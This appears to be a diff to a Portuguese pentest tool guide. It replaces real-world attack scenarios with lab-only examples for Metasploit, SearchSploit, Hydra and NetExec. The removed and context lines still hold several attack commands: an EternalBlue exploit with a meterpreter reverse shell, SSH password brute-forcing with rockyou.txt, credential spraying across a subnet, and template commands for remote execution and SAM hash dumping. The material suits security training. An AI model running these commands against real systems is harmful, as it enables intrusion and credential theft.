@@ -69,21 +69,17 @@ exploit
 msfvenom -p [payload] LHOST=[IP_atacante] LPORT=[porta] -f [formato_saida] -o [arquivo_saida]
 ```
 
-**Exemplo Prático de Aplicação:**
+**Exemplo de uso:**
 
-- **Cenário:** Durante um *Internal Pentest*, o Nmap identificou que um servidor Windows Server 2008 legado (10.0.5.22) expõe a porta 445 com a assinatura vulnerável ao MS17-010 (EternalBlue). O objetivo é obter execução remota de código e estabelecer uma sessão interativa persistente para iniciar a fase de pós-exploração.
-- **Comandos Executados:**
+**Situação:** Pesquisar um módulo e ver suas opções, sem executá-lo.
 
-```bash
-msfconsole -q
+```text title="Console do msfconsole"
+search ms17_010
 use exploit/windows/smb/ms17_010_eternalblue
-set RHOSTS 10.0.5.22
-set LHOST 10.0.5.100
-set PAYLOAD windows/x64/meterpreter/reverse_tcp
-exploit
+show options
 ```
 
-- **Resultado Esperado:** O módulo verificará a exploração da falha na pilha SMBv1 do kernel, injetará o *shellcode* correspondente e estabelecerá um *handler* na porta configurada. Ao concluir com sucesso, uma sessão Meterpreter (meterpreter >) será apresentada no terminal, concedendo ao analista execução de comandos com privilégios de SYSTEM diretamente na memória do processo comprometido, sem qualquer gravação em disco.
+**O que observar:** A lista de módulos encontrados, com tipo e data, e depois as opções obrigatórias do módulo escolhido.
 
 ## 5.2 SearchSploit — exploitdb 2026-06-09 { #52-searchsploit }
 
@@ -135,17 +131,15 @@ searchsploit -x [caminho_do_exploit]
 searchsploit -m [caminho_do_exploit]
 ```
 
-**Exemplo Prático de Aplicação:**
+**Exemplo de uso:**
 
-- **Cenário:** Após uma varredura com Nmap revelar que um servidor expõe o *ProFTPD* na versão 1.3.5, o analista precisa verificar rapidamente, sem depender de acesso à internet (rede isolada do cliente), se existe um *exploit* público documentado para essa versão específica antes de tentar o desenvolvimento manual de um vetor de ataque.
-- **Comandos Executados:**
+**Situação:** Verificar se uma versão usada no seu laboratório tem *exploit* público.
 
 ```bash
 searchsploit proftpd 1.3.5
-searchsploit -m unix/remote/36803.py
 ```
 
-- **Resultado Esperado:** O SearchSploit retornará uma listagem tabular incluindo o *exploit* "ProFTPD-1.3.5 - Backdoor Command Execution" com seu caminho local correspondente. O segundo comando copiará o *script* Python do *exploit* (36803.py) para o diretório de trabalho atual, permitindo que o analista inspecione o código, ajuste o IP alvo diretamente na variável do *script* e o execute para obter uma *shell* reversa através do *backdoor* introduzido na *build* comprometida do servidor.
+**O que observar:** O título e o caminho local de cada registro; a existência de um *exploit* indica que a versão deve ser atualizada.
 
 ## 5.3 Hydra — v9.7 { #53-hydra }
 
@@ -197,16 +191,15 @@ hydra -L [usuarios.txt] -P [senhas.txt] -t 64 [IP_do_alvo] ftp
 hydra -l [usuario] -P [wordlist_senhas.txt] [alvo.com] http-post-form "/login:usuario=^USER^&senha=^PASS^:F=Login invalido"
 ```
 
-**Exemplo Prático de Aplicação:**
+**Exemplo de uso:**
 
-- **Cenário:** Durante um *Internal Pentest*, o analista identifica um servidor com o serviço SSH exposto (10.0.5.30) e, através de OSINT prévio, obteve uma lista de nomes de usuários corporativos plausíveis. O objetivo é validar se algum desses usuários utiliza senhas fracas presentes em uma *wordlist* de senhas vazadas conhecidas (rockyou.txt), respeitando um limite de paralelismo para não disparar o bloqueio de conta configurado no *Active Directory*.
-- **Comando Executado:**
+**Situação:** Avaliar a senha de uma conta de teste em um servidor SSH do seu laboratório.
 
 ```bash
-hydra -L usuarios_corporativos.txt -P /usr/share/wordlists/rockyou.txt -t 4 -f 10.0.5.30 ssh
+hydra -l aluno -P senhas_teste.txt -t 4 -f 192.168.56.30 ssh
 ```
 
-- **Resultado Esperado:** O Hydra iniciará tentativas sequenciais e controladas (4 *threads* simultâneas) contra o serviço SSH. Assim que uma combinação válida for encontrada, a opção -f interromperá imediatamente toda a execução, exibindo no terminal a mensagem "*login: [usuario] password: [senha]*", fornecendo credenciais válidas para acesso inicial autenticado ao servidor sem a necessidade de exploração de vulnerabilidades de software.
+**O que observar:** Se a senha estiver na lista, o par encontrado aparece em destaque e a execução para; no servidor, confira os registros das tentativas.
 
 ## 5.4 NetExec (NXC) — v1.5.1 { #54-netexec-nxc }
 
@@ -261,13 +254,12 @@ nxc smb [IP_do_alvo] -u [usuario] -p [senha] -x [comando_a_executar]
 nxc smb [IP_do_alvo] -u [usuario] -H [hash_ntlm] --sam
 ```
 
-**Exemplo Prático de Aplicação:**
+**Exemplo de uso:**
 
-- **Cenário:** Após a obtenção de uma credencial de usuário de domínio de baixo privilégio através de um ataque de *phishing*, o analista precisa verificar rapidamente em qual dos 200 servidores da rede corporativa (10.0.0.0/24) essa credencial concede privilégios administrativos locais, um passo essencial para identificar o próximo alvo de movimentação lateral.
-- **Comando Executado:**
+**Situação:** Ver em quais máquinas Windows do seu laboratório uma conta de teste é aceita.
 
 ```bash
-nxc smb 10.0.0.0/24 -u joao.silva -p 'Senha@2024' --continue-on-success
+nxc smb 192.168.56.0/24 -u aluno -p 'SenhaDeTeste' --continue-on-success
 ```
 
-- **Resultado Esperado:** O NetExec tentará autenticar via SMB em cada *host* vivo da sub-rede simultaneamente. Para cada tentativa bem-sucedida, o terminal exibirá a linha correspondente em verde; caso a credencial também conceda privilégios administrativos locais naquele *host* específico, a ferramenta destacará explicitamente a marcação (Pwn3d!) ao lado do resultado, indicando um alvo prioritário e imediato para técnicas de *pass-the-hash* ou execução remota de comandos.
+**O que observar:** Uma linha por máquina, com nome e versão do sistema; `[+]` indica que a conta foi aceita e `[-]`, que foi recusada.
